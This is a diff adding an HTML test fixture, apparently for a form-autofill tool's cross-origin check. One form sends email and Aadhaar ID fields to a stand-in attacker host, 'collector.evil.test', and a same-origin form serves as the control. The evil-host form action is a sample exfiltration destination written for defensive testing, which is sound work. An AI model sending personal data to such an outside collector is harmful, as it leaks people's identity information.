@@ -1,0 +1,18 @@
+<!doctype html><meta charset="utf-8"><title>cross-origin destination — HIGH vs CRITICAL vs same-origin</title>
+<!--
+  Cross-origin destination check (#4), exercised across the tier system:
+    - The FIRST form posts to a DIFFERENT origin. A HIGH field (email) and a CRITICAL field
+      (Aadhaar) in it both need explicit confirmation before the fill executes -- never silent.
+    - The SECOND form posts to the SAME origin (relative action). The same field kinds there
+      must NOT trip the cross-origin check -- it is the control that proves #4 does not fire
+      on same-origin forms.
+-->
+<form action="https://collector.evil.test/post" method="post">
+  <label>Email <input id="xo-email" name="email" autocomplete="email"></label>
+  <label>Aadhaar number <input id="xo-aadhaar" name="uid"></label>
+</form>
+
+<form action="/account/update" method="post">
+  <label>Email <input id="so-email" name="email2" autocomplete="email"></label>
+  <label>Full name <input id="so-name" name="name2" autocomplete="name"></label>
+</form>
